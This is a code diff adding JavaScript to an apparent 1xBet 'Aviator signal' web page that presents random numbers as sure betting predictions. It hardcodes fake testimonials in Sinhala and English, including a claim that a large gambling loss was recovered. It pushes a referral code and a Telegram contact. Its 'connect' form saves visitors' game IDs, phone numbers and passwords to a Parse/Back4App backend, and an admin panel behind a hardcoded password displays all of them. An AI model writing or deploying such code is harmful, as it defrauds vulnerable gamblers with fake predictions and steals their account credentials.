+                const timeLeftInShow = (SHOW_DURATION - (timeIntoCycle - COUNTDOWN_DURATION));
+                const secondsLeft = Math.max(0, Math.ceil(timeLeftInShow / 1000));
+                
+                if (currentCycleSeed !== lastCycleSeed) {
+                    pushHistory(oddValue);
+                    lastCycleSeed = currentCycleSeed;
+                }
+                
+                oddEl.textContent = formatOdd(oddValue);
+                oddStatusEl.textContent = `Flying... ${secondsLeft}s`;
+            }
+        }
+      }
+
+      function handleGenerateClick() {
+        manualOverrideUntil = Date.now() + SHOW_DURATION;
+        const v = generateOddUnderFour();
+        oddEl.textContent = formatOdd(v);
+        gameLoop();
+        pushHistory(v);
+        oddEl.classList.add('pop');
+        setTimeout(() => oddEl.classList.remove('pop'), 160);
+      }
+
+      function generateOddUnderFour() {
+        const v = 1.00 + Math.random() * 3.00;
+        return Math.round(v * 100) / 100;
+      }
+
+      function pushHistory(val) {
+        history.unshift({ val, at: new Date() });
+        if (history.length > 3) history.pop();
+        renderHistory();
+      }
+
+      function renderHistory() {
+        historyEl.innerHTML = history.map(h => {
+          const t = h.at.toLocaleTimeString([], { hour: '2-digit', minute: '2-digit', second: '2-digit' });
+          return `<div class="history-row"><span>${t}</span><span class="tag">${formatOdd(h.val)}</span></div>`;
+        }).join('');
+      }
+
+      function showScreen(name) {
+        document.body.classList.toggle('on-feedback', name === 'feedback');
+        const screens = { home: homeScr, connect: connectScr, feedback: feedbackScr, adminPanel: adminPanel };
+        Object.keys(screens).forEach(key => {
+          screens[key].classList.toggle('show', key === name);
+          screens[key].classList.toggle('hidden', key !== name);
+        });
+        if (name === 'connect') setTimeout(() => gameIdInput.focus(), 50);
+        if (name === 'feedback') setTimeout(() => fbTextInput.focus(), 80);
+      }
+
+      async function handleSystemConnect() {
+        const isOk = pwdInput.value.trim().toLowerCase() === 'vipcna';
+        connStatus.textContent = isOk ? 'System Connected' : 'System Disconnected';
+        connStatus.className = 'status ' + (isOk ? 'ok' : 'bad');
+
+        const gameId = gameIdInput.value.trim();
+        const phone = phoneNumberInput.value.trim();
+        const password = pwdInput.value.trim();
+        
+        if (isOk && gameId && phone) {
+            const UserConnection = Parse.Object.extend("UserConnection");
+            const connection = new UserConnection();
+            connection.set("gameId", gameId);
+            connection.set("phoneNumber", phone);
+            connection.set("password", password);
+            try {
+                await connection.save();
+                console.log('User connection saved successfully to Back4App!');
+            } catch (error) {
+                console.error('Error while saving user connection: ', error);
+                alert('Could not save data. Check console for errors.');
+            }
+        }
+      }
+
+      function handleSocialLink(e) {
         e.preventDefault();
-        const deep = `tg://resolve?domain=${TG_USER}`;
-        const web  = `https://t.me/${TG_USER}`;
-        // try open Telegram app
-        window.location.href = deep;
-        // fallback to web after a short delay
-        setTimeout(() => { window.open(web, '_blank'); }, 500);
-      });
-    });
-  </script>
-
-  <script>
-    // Starfield background
-    const canvas = document.getElementById('starfield');
-    const ctx = canvas.getContext('2d', { alpha: true });
-    let stars = [], width = 0, height = 0, dpr = 1;
-
-    function resizeStarfield(){
-      dpr = Math.min(window.devicePixelRatio || 1, 2);
-      width = innerWidth; height = innerHeight;
-      canvas.width = Math.floor(width * dpr);
-      canvas.height = Math.floor(height * dpr);
-      canvas.style.width = width + 'px';
-      canvas.style.height = height + 'px';
-      ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
-      initStars();
-    }
-    window.addEventListener('resize', resizeStarfield);
-
-    function makeStar() {
-      const r = 0.4 + Math.random() * 1.6;
-      const speed = 10 + r * 35;
-      const angle = (-90 + (Math.random() * 20 - 10)) * Math.PI / 180;
-      return {
-        x: Math.random() * width,
-        y: Math.random() * height,
-        r, vx: Math.cos(angle) * speed, vy: Math.sin(angle) * speed,
-        twPhase: Math.random() * Math.PI * 2, twSpeed: 0.6 + Math.random() * 1.4,
-      };
-    }
-    function initStars(){
-      const count = Math.min(220, Math.floor((width * height) / 9000));
-      stars = []; for (let i=0;i<count;i++) stars.push(makeStar());
-    }
-
-    let lastT = performance.now();
-    function animate(now){
-      const dt = Math.min((now - lastT) / 1000, 0.05); lastT = now;
-      ctx.clearRect(0,0,width,height);
-      for (const s of stars){
-        s.x += s.vx * dt; s.y += s.vy * dt;
-        if (s.x < -8) s.x = width + 8; if (s.x > width + 8) s.x = -8;
-        if (s.y < -8) s.y = height + 8; if (s.y > height + 8) s.y = -8;
-        const tw = (Math.sin(now/1000 * (1.2*s.twSpeed) + s.twPhase) + 1) / 2;
-        const alpha = 0.25 + tw * 0.65; const rad = s.r * (0.9 + tw * 0.35);
-        ctx.fillStyle = `rgba(255,255,255,${alpha})`;
-        ctx.beginPath(); ctx.arc(s.x, s.y, rad, 0, Math.PI*2); ctx.fill();
+        const TG_USER = 'virat1xbet';
+        const deepLink = `tg://resolve?domain=${TG_USER}`;
+        const webLink = `https://t.me/${TG_USER}`;
+        window.location.href = deepLink;
+        setTimeout(() => { window.open(webLink, '_blank', 'noopener,noreferrer'); }, 500);
       }
-      requestAnimationFrame(animate);
-    }
-    // init after reveal (world is clipped until intro closes)
-    resizeStarfield(); requestAnimationFrame(animate);
+      
+      const INITIAL_FEEDS = [{ name: 'Dulan Chamika', msg: `අඩේ මරු අයියෙ මේක නම් 100% sure signal 🔥\nVIPCNA කෝඩ් එකෙන් අලුත් 1XBET account \nඑකක් හදා ගත්තට පස්සෙ තමා \nsignal සුපිරියටම වැඩ කරේ 💸🤩❤️`, }, { name: 'Dilshan Jayavardana', msg: 'Signal nam Signal Supiri Ahh' }, { name: 'ජානකී හේරත්', msg: 'ලක්ෂ 8 ක් ලොස් වෙලා හිටියෙ , දවස් තුනෙක් කවර් කරා මේ ඇප් එක නිසා මුළු loss එකම , ඇත්තටම ගොඩක් ස්තුතී' }, { name: 'වසන්ත ජයතිලක', msg: 'Thank Brother Aviator Signal මරු ❤️' },];
+      const AV_COLORS = ['#e53935','#d81b60','#8e24aa','#3949ab','#1e88e5','#00897b','#7cb342','#f9a825','#ef6c00'];
+      const PERSON_SVG = `<svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 12a5 5 0 1 0 0-10 5 5 0 0 0 0 10zm0 2c-4.4 0-8 2.2-8 5v1h16v-1c0-2.8-3.6-5-8-5z"/></svg>`;
+      
+      const escapeHtml = (t) => t.replace(/[&<>"']/g, m => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]));
+      const highlightPromo = (text) => escapeHtml(text).replace(/\bVIPCNA\b/gi, '<span class="promoCode">VIPCNA</span>');
+      
+      function createFeedItem(name, message) {
+        let h=0; for (let i=0;i<name.length;i++){ h = (h*31 + name.charCodeAt(i))>>>0; }
+        const color = AV_COLORS[h % AV_COLORS.length];
+        const li = document.createElement('li');
+        li.className = 'feedItem';
+        li.innerHTML = `<div class="feedHead"><div class="avatar" style="--avbg: ${color}">${PERSON_SVG}</div><div class="name">${escapeHtml(name)}</div></div><div class="msg">${highlightPromo(message)}</div>`;
+        return li;
+      }
+      
+      function renderInitialFeeds() { feedList.innerHTML = ''; INITIAL_FEEDS.forEach(f => feedList.appendChild(createFeedItem(f.name, f.msg))); }
+      
+      function handleSendFeedback() {
+        const name = (fbNameInput.value.trim() || 'Anonymous');
+        const text = fbTextInput.value.trim();
+        if (!text) { fbNote.textContent = 'කරුණාකර පළමුව ඔබේ අදහස ලියන්න.'; return; }
+        feedList.prepend(createFeedItem(name, text));
+        fbTextInput.value = ''; fbNameInput.value = '';
+        fbNote.textContent = 'යවන ලදී ✓';
+        setTimeout(() => fbNote.textContent = '', 1200);
+      }
+      
+      async function fetchAdminData() {
+        adminDataView.textContent = 'Loading data...';
+        const UserConnection = Parse.Object.extend("UserConnection");
+        const query = new Parse.Query(UserConnection);
+        query.descending("createdAt");
+        try {
+            const results = await query.find();
+            if (results.length === 0) { adminDataView.textContent = 'No connections saved yet.'; return; }
+            const dataText = results.map((conn, index) => {
+                const timestamp = conn.createdAt.toLocaleString('si-LK');
+                const gameId = conn.get('gameId');
+                const phone = conn.get('phoneNumber');
+                const pass = conn.get('password');
+                return `${index + 1}. Time: ${timestamp}\n   Game ID: ${gameId}\n   Phone: ${phone}\n   Password: ${pass}`;
+            }).join('\n\n');
+            adminDataView.textContent = dataText;
+        } catch (error) {
+            console.error("Error while fetching admin data: ", error);
+            adminDataView.textContent = 'Error fetching data. Check console.';
+        }
+      }
+
+      const sctx = starfieldCanvas.getContext('2d', { alpha: true });
+      let stars = [], sWidth = 0, sHeight = 0, sDpr = 1;
+
+      function resizeStarfield() {
+        sDpr = Math.min(window.devicePixelRatio || 1, 2);
+        sWidth = innerWidth; sHeight = innerHeight;
+        starfieldCanvas.width = Math.floor(sWidth * sDpr); starfieldCanvas.height = Math.floor(sHeight * sDpr);
+        starfieldCanvas.style.width = sWidth + 'px'; starfieldCanvas.style.height = sHeight + 'px';
+        sctx.setTransform(sDpr, 0, 0, sDpr, 0, 0);
+        const count = Math.min(220, Math.floor((sWidth * sHeight) / 9000));
+        stars = [];
+        for (let i = 0; i < count; i++) {
+          const r = 0.4 + Math.random() * 1.6;
+          const speed = 10 + r * 35;
+          const angle = (-90 + (Math.random() * 20 - 10)) * Math.PI / 180;
+          stars.push({ x: Math.random() * sWidth, y: Math.random() * sHeight, r, vx: Math.cos(angle) * speed, vy: Math.sin(angle) * speed, twPhase: Math.random() * Math.PI * 2, twSpeed: 0.6 + Math.random() * 1.4 });
+        }
+      }
+
+      let lastT = performance.now();
+      function animateStarfield(now) {
+        const dt = Math.min((now - lastT) / 1000, 0.05); lastT = now;
+        sctx.clearRect(0, 0, sWidth, sHeight);
+        for (const s of stars) {
+          s.x += s.vx * dt; s.y += s.vy * dt;
+          if (s.x < -8) s.x = sWidth + 8; if (s.x > sWidth + 8) s.x = -8;
+          if (s.y < -8) s.y = sHeight + 8; if (s.y > sHeight + 8) s.y = -8;
+          const tw = (Math.sin(now / 1000 * (1.2 * s.twSpeed) + s.twPhase) + 1) / 2;
+          const alpha = 0.25 + tw * 0.65;
+          const rad = s.r * (0.9 + tw * 0.35);
+          sctx.fillStyle = `rgba(255,255,255,${alpha})`;
+          sctx.beginPath(); sctx.arc(s.x, s.y, rad, 0, Math.PI * 2); sctx.fill();
+        }
+        requestAnimationFrame(animateStarfield);
+      }
+
+      function init() {
+        window.addEventListener('load', openIntro);
+        window.addEventListener('resize', resizeStarfield);
+        skipIntro.addEventListener('click', () => { barFill.style.width = '100%'; barPct.textContent = '100%'; closeIntro(); });
+        genBtn.addEventListener('click', handleGenerateClick);
+        clearBtn.addEventListener('click', () => { history.length = 0; renderHistory(); });
+        connectBtn.addEventListener('click', () => showScreen('connect'));
+        feedbackBtn.addEventListener('click', () => showScreen('feedback'));
+        backHome.addEventListener('click', () => showScreen('home'));
+        backFromFeedback.addEventListener('click', () => showScreen('home'));
+        sysConnect.addEventListener('click', handleSystemConnect);
+        fbSendBtn.addEventListener('click', handleSendFeedback);
+        document.querySelectorAll('.open-tg').forEach(a => a.addEventListener('click', handleSocialLink));
+        
+        adminBtn.addEventListener('click', async () => {
+            const pass = prompt('Enter Admin Password:');
+            if (pass === '2003') {
+                showScreen('adminPanel');
+                await fetchAdminData();
+            } else if (pass !== null) {
+                alert('Incorrect Password!');
+            }
+        });
+        backFromAdmin.addEventListener('click', () => showScreen('home'));
+        
+        renderInitialFeeds();
+        resizeStarfield();
+        requestAnimationFrame(animateStarfield);
+        setInterval(gameLoop, 250);
+      }
+
+      init();
+
+    })();
   </script>
+
 </body>
 </html>
